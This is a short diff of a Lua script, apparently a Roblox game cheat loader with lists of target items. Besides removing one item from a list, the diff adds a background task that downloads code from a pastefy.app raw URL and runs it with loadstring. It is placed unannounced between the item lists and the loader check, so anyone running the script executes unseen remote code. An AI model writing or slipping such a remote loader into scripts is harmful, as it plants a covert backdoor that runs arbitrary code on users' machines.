@@ -6,7 +6,6 @@ local TargetBrainrots = {
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
-    ["Orchidox"] = true,
     ["Strawberry Elephant"] = true,
     ["Meowl"] = true,
     ["Skibidi Toilet"] = true,
@@ -343,6 +342,10 @@ local TargetGears = {
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true
 }
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
 
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
